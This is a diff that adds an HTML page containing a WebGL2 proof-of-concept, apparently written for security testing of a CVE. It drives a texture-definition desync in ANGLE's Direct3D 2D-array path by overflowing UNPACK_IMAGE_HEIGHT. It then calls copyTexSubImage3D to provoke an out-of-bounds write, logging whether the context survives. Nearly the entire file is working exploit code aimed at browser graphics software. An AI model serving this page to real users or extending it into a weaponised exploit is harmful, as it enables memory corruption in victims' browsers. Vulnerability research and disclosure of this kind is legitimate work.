@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<body>
+<canvas id="c" width="64" height="64"></canvas>
+<script>
+/*
+ * V-2DArray variant of the Mozilla PoC (Bugzilla 2058066 / CVE-2026-92009).
+ * Same desync shape, different target: TextureD3D_2DArray::setImage
+ * redefines the backend BEFORE the computeDepthPitch validation
+ * (TextureD3D.cpp:3420-3450 HEAD), so an UNPACK_IMAGE_HEIGHT overflow
+ * fails AFTER the backend has already shrunk -> frontend/backend desync,
+ * then copyTexSubImage3D -> Image11::copyFromFramebuffer OOB write.
+ * Written for the MSRC V-3D live differential test (24 Dec 2026).
+ * Logging mirrors mozilla-poc.html (TESTLOG via console.error) plus
+ * isContextLost() oracles after each step.
+ */
+function log(m) { console.error("TESTLOG " + m); }
+try {
+  var gl = document.getElementById("c").getContext("webgl2");
+  gl.getExtension("EXT_color_buffer_float");
+  var M3 = gl.getParameter(gl.MAX_3D_TEXTURE_SIZE);
+  var ML = gl.getParameter(gl.MAX_ARRAY_TEXTURE_LAYERS);
+  var L1 = Math.min(1024, M3 >> 1);
+  log("MAX3D=" + M3 + " MAXLAYERS=" + ML + " L1=" + L1);
+  var tex = gl.createTexture();
+  gl.bindTexture(gl.TEXTURE_2D_ARRAY, tex);
+  gl.texImage3D(gl.TEXTURE_2D_ARRAY, 0, gl.RGB32F, 4, 4, 4, 0, gl.RGB, gl.FLOAT, new Float32Array(4 * 4 * 4 * 3));
+  gl.texImage3D(gl.TEXTURE_2D_ARRAY, 1, gl.RGB32F, 2, L1, 1, 0, gl.RGB, gl.FLOAT, new Float32Array(2 * L1 * 3));
+  log("setup err=" + gl.getError().toString(16));
+  log("lost after setup=" + gl.isContextLost());
+  gl.pixelStorei(gl.UNPACK_IMAGE_HEIGHT, 0x7fffffff);
+  gl.texImage3D(gl.TEXTURE_2D_ARRAY, 1, gl.RGB32F, L1, 1, 1, 0, gl.RGB, gl.FLOAT, new Float32Array(L1 * 3));
+  log("desync err=" + gl.getError().toString(16));
+  log("lost after desync=" + gl.isContextLost());
+  gl.pixelStorei(gl.UNPACK_IMAGE_HEIGHT, 0);
+  var rb = gl.createRenderbuffer();
+  gl.bindRenderbuffer(gl.RENDERBUFFER, rb);
+  gl.renderbufferStorage(gl.RENDERBUFFER, gl.RGBA32F, 16, 16);
+  var fb = gl.createFramebuffer();
+  gl.bindFramebuffer(gl.FRAMEBUFFER, fb);
+  gl.framebufferRenderbuffer(gl.FRAMEBUFFER, gl.COLOR_ATTACHMENT0, gl.RENDERBUFFER, rb);
+  gl.clearColor(1, 0, 0, 1);
+  gl.clear(gl.COLOR_BUFFER_BIT);
+  gl.bindTexture(gl.TEXTURE_2D_ARRAY, tex);
+  gl.copyTexSubImage3D(gl.TEXTURE_2D_ARRAY, 1, 0, L1 - 16, 0, 0, 0, 2, 16);
+  log("copy err=" + gl.getError().toString(16));
+  log("lost after copy=" + gl.isContextLost());
+  gl.finish();
+  log("survived");
+} catch (e) { log("EXC " + e); }
+</script>
+</body>
+</html>
